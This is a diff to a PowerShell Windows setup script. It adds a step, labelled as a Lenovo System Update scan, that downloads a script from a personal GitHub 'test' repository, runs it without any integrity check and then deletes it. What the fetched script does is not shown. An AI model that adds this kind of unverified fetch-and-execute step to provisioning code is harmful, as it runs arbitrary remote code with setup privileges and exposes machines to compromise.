@@ -274,7 +274,17 @@ if ($doJoinDomain) {
 }
 
 # -------------------------------------------------------------------------
-# 9. Reboot (Guaranteed to execute even if prior steps logged warnings)
+# 9. Execution Path: Lenovo System Update scan
+# -------------------------------------------------------------------------
+
+$scriptUrl = "https://raw.githubusercontent.com/snwaters/test/refs/heads/main/lsu.ps1"
+$tempScript = Join-Path $env:TEMP "lsu.ps1"
+Invoke-WebRequest -Uri $scriptUrl -OutFile $tempScript -UseBasicParsing
+& $tempScript
+Remove-Item -Path $tempScript -Force -ErrorAction SilentlyContinue
+
+# -------------------------------------------------------------------------
+# 10. Reboot (Guaranteed to execute even if prior steps logged warnings)
 # -------------------------------------------------------------------------
 if ($SkipReboot) {
     Write-Step 'SkipReboot flag detected. SetupComplete finished without reboot.'
